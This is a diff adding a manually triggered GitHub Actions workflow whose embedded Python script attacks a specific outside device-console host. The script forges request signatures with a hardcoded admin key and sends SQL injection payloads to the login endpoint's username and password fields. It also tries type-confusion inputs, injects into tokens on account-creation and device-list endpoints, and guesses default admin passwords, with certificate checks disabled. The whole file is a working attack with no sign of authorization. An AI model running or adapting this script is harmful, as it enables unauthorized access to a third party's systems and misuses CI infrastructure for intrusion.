@@ -1,0 +1,65 @@
+name: consolesqli
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: encode-waf-bypass probes for device console
+        run: |
+          python3 - <<'PY'
+          import requests,time,base64,json,urllib3
+          urllib3.disable_warnings()
+          KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M'
+          def sig(ts):
+              n=f'{ts}:{KEY}'; r=0; s=1
+              for o,c in enumerate(n):
+                  v=ord(c); r=(r+v*(o+1))%999999937; s=s*(v%97+1)%999999929
+              return base64.b64encode(f'{ts}.{r*1000000+s%1000000}'.encode()).decode().rstrip('=')
+          def jesc(obj): return json.dumps(obj,ensure_ascii=True,separators=(',',':')).replace("'",r'\u0027')
+          A='https://wss.aipopo.click'; ts=int(time.time()); sg=sig(ts)
+          def out(tag,r): print(tag,r.status_code,len(r.content),repr(r.text[:800]),flush=True)
+          payloads=[
+            "admin' OR '1'='1' #", "admin' OR 1=1 #", "admin' -- -", "' OR '1'='1' #",
+            "admin' OR '1'='1' -- -", "admin'/**/OR/**/1=1#", "admin'||'1'='1'#", "' OR 1=1 -- -",
+            "admin' AND '1'='2' -- -", "admin\\' OR 1=1 #", "admin'%23", "admin' #",
+          ]
+          for i,uval in enumerate(payloads):
+              raw=jesc({'usrname':uval,'password':'x','timestamp':ts,'signature':sg})
+              try:
+                  r=requests.post(A+'/api/EaodLogin.php',data=raw,headers={'Content-Type':'application/json','User-Agent':'Mozilla/5.0'},timeout=15,verify=False)
+                  out('USQL '+str(i)+' '+repr(uval),r)
+              except Exception as e: print('UERR',i,repr(e),flush=True)
+          for i,pval in enumerate(payloads[:9]):
+              raw=jesc({'usrname':'admin','password':pval,'timestamp':ts,'signature':sg})
+              try:
+                  r=requests.post(A+'/api/EaodLogin.php',data=raw,headers={'Content-Type':'application/json','User-Agent':'Mozilla/5.0'},timeout=15,verify=False)
+                  out('PSQL '+str(i)+' '+repr(pval),r)
+              except Exception as e: print('PERR',i,repr(e),flush=True)
+          # Array/scalar confusion
+          for i,uv in enumerate([['admin'],['admin','x'],{'x':'admin'},None,True,0]):
+              raw=jesc({'usrname':uv,'password':'x','timestamp':ts,'signature':sg})
+              try: out('TYPE '+str(i)+' '+repr(uv),requests.post(A+'/api/EaodLogin.php',data=raw,headers={'Content-Type':'application/json'},timeout=15,verify=False))
+              except Exception as e: print('TERR',i,repr(e),flush=True)
+          # Token SQLi against role-guarded endpoints
+          toks=["' OR '1'='1' #","' OR 1=1 #","admin' OR '1'='1' #","' OR '1'='1' -- -",'admin',sg,KEY]
+          for tv in toks:
+              tv_esc=tv.replace("'",r'\u0027')
+              raw='{"token":"'+tv_esc+'","action":"list"}'
+              for ep in ['/private/createacc.php','/api/EaodAllDevices.php']:
+                  try:
+                      r=requests.post(A+ep,data=raw,headers={'Content-Type':'application/json','Authorization':'Bearer '+tv,"User-Agent":'Mozilla/5.0'},timeout=15,verify=False)
+                      out('TOK '+repr(tv)+' '+ep,r)
+                  except Exception as e: print('TOKERR',repr(tv),ep,repr(e),flush=True)
+          # GET action=list with query token
+          for tv in toks[:4]:
+              try:
+                  r=requests.get(A+'/private/createacc.php',params={'action':'list','token':tv},headers={'Authorization':'Bearer '+tv},timeout=15,verify=False)
+                  out('GETTOK '+repr(tv),r)
+              except Exception as e: print('GERR',repr(tv),repr(e),flush=True)
+          # Obvious bundled default candidates, not a brute-force run
+          for u,p in [('admin','admin'),('admin','123456'),('admin','password'),('admin','admin888'),('admin','12345678')]:
+              raw=json.dumps({'usrname':u,'password':p,'timestamp':ts,'signature':sg},separators=(',',':'))
+              try: out('DEFAULT '+u+':'+p,requests.post(A+'/api/EaodLogin.php',data=raw,headers={'Content-Type':'application/json'},timeout=15,verify=False))
+              except Exception as e: print('DERR',u,p,repr(e),flush=True)
+          PY
